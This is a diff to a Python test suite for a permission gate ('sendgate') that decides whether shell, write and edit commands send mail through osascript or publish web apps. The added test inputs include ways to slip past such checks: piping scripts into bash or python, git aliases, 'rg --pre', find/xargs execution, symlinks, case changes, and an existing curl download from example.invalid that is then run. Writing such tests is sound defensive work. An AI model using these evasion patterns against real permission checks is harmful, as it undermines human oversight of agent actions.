@@ -34,6 +34,8 @@ for i in range(120):
 put("slow.sh", 'tell app "Mail" ' * 60_000)
 quiet = lambda: 'bundleID="com.google.Chrome"'
 ASK = [
+    "cat run.sh | bash", "cat m.py | python3 -", "cd . && python3 m.py",
+    "bash < run.sh", "echo a > b; bash run.sh", "echo a >b 2>&1 && ./run.sh",
     "ls\nbash run.sh", "bash \\\n  run.sh", "echo it's\nbash run.sh", "ls\nosascript nope.scpt",
     "echo '<<' ; base64 -d x > z.scpt; osascript z.scpt", "cat > z.js <<'E'\n1\nE\ncurl -o z.js https://example.invalid/a; osascript z.js", "cat > z.js <<E\n$X\nE\nosascript z.js",
     "osascript " + " ".join("m%d.txt" % i for i in range(120)), "echo " + "x" * 300_000,
@@ -56,7 +58,7 @@ ASK = [
     """python3 -c "from Foundation import NSAppleScript; NSAppleScript.alloc().initWithSource_('tell application \\"Mail\\" to send m')" """,
 ]
 FINE = [
-    "cat > f.applescript <<'E'\ntell application \"Finder\" to activate\nE\nosascript f.applescript", "/bin/ls", "osascript -l JavaScript -e '1+1'",
+    "python3 - big.sh <<'P'\nprint(1)\nP", "cat note.py | python3 -",     "git show HEAD:a > big.sh && wc -l big.sh",     "cat > f.applescript <<'E'\ntell application \"Finder\" to activate\nE\nosascript f.applescript", "/bin/ls", "osascript -l JavaScript -e '1+1'",
     "ls -la", "grep -rn 메시지 .", "git commit -m 'Mail 앱 메시지 보내기'", "osascript ok.applescript", "python3 note.py", "cat a.applescript", "shortcuts list",
     """osascript -e 'tell application "Mail" to get subject of messages of inbox'""",
     """osascript -e 'tell application "Finder" to get name of front window'""",
@@ -83,11 +85,17 @@ open(tmp + "/data/newapp.env", "w").write('A=1\nWEB_DIR="%s/web-apps"\n' % tmp)
 put("up.sh", "bash newapp.sh publish .")
 put("down.sh", "bash newapp.sh shot .")
 NEW = HERE + "/tools/newapp/newapp.sh"
-POST = ["bash %s publish ~/Projects/a" % NEW, 'bash "$KIT/newapp.sh" publish .', "bash newapp.sh 'publish' .", "a=publish; bash newapp.sh $a .", "bash up.sh", "ls\n./up.sh", "cp -r a ~/x/web-apps/a", "cd %s/web-apps && cp ~/a ." % tmp, 'cp a "$WEB_DIR/a"', "cat a > ~/x/web-apps/a/index.html"]
-KEEP = ["bash %s unpublish ." % NEW, "bash %s shot ." % NEW, "bash down.sh", "grep -n publish newapp.sh", "ls ~/x/web-apps", "npm run build", "git commit -m 'publish'"]
+POST = ["bash %s publish ~/Projects/a" % NEW, 'bash "$KIT/newapp.sh" publish .', "bash newapp.sh 'publish' .", "a=publish; bash newapp.sh $a .", "bash up.sh", "ls\n./up.sh", "cp -r a ~/x/web-apps/a", "cd %s/web-apps && cp ~/a ." % tmp, 'cp a "$WEB_DIR/a"', "cat a > ~/x/web-apps/a/index.html", "bash same.sh publish .", "./link.sh publish .", "bash newapp.sh $x .", "cat <(bash newapp.sh publish .)",
+        "git -c alias.x='!bash newapp.sh publish .' x", "rg --pre ./up.sh x", "rg --pre=./up.sh x", "find . -exec bash up.sh +", "ls | xargs bash up.sh", "git diff --output=%s/web-apps/a.html" % tmp, "sed -n 'w %s/web-apps/a.html' a" % tmp, "cp a ~/x/Web-Apps/a", "cp a %s/real-site/a" % tmp]
+KEEP = ["bash same.sh shot .", "bash %s unpublish ." % NEW, "bash %s shot ." % NEW, "bash down.sh", "grep -n publish newapp.sh", "ls ~/x/web-apps", "npm run build", "git commit -m 'publish'"]
 D = tmp + "/data"
+os.makedirs(tmp + "/real-site/a")
+os.symlink(tmp + "/real-site", tmp + "/web-apps")
+os.symlink(NEW, tmp + "/link.sh")
+with open(NEW, encoding="utf-8") as f:
+    put("same.sh", f.read())
 bad += [("올리기 안 물음", c) for c in POST if not sendgate.posts("Bash", {"command": c}, D, tmp)] + [("올리기 괜히 물음", c) for c in KEEP if sendgate.posts("Bash", {"command": c}, D, tmp)]
-if not sendgate.posts("Write", {"file_path": tmp + "/web-apps/a/index.html"}, D, tmp) or sendgate.posts("Write", {"file_path": tmp + "/a.html"}, D, tmp) or sendgate.posts("Bash", {"command": POST[0]}, tmp, tmp):
+if not sendgate.posts("Write", {"file_path": tmp + "/web-apps/a/index.html"}, D, tmp) or sendgate.posts("Write", {"file_path": tmp + "/a.html"}, D, tmp) or not sendgate.posts("Write", {"file_path": tmp + "/real-site/a/b.html"}, D, tmp) or not sendgate.posts("Edit", {"file_path": tmp + "/WEB-APPS/a/b.html"}, D, tmp) or not sendgate.posts("Bash", {"command": POST[0]}, tmp, tmp) or sendgate.posts("Write", {"file_path": tmp + "/a.html"}, tmp, tmp):
     bad.append(("올리기", "파일 쓰기·올릴 곳 없음"))
 t0 = time.time()
 sendgate.sends("bash slow.sh", tmp, None, quiet)
